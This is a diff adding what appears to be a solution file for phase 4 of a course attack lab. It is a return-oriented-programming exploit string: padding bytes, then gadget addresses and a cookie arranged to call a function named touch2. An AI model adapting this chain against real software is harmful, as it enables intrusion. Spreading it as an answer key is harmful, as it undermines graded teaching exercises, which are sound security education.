@@ -1,0 +1,15 @@
+/* Phase 4: ROP attack to call touch2 with cookie */
+/* Cookie: 0x3e52dff5 */
+/* Gadgets:
+   popq %rax @ 0x555555555e30
+   movq %rax, %rdi @ 0x555555555e26
+   touch2 @ 0x555555555cb5
+*/
+
+00 00 00 00 00 00 00 00   /* padding bytes 1-8 */
+00 00 00 00 00 00 00 00   /* padding bytes 9-16 */
+00 00 00 00 00 00 00 00   /* padding bytes 17-24 */
+30 5e 55 55 55 55 00 00   /* gadget 1: popq %rax */
+f5 df 52 3e 00 00 00 00   /* cookie value */
+26 5e 55 55 55 55 00 00   /* gadget 2: movq %rax, %rdi */
+b5 5c 55 55 55 55 00 00   /* touch2 */
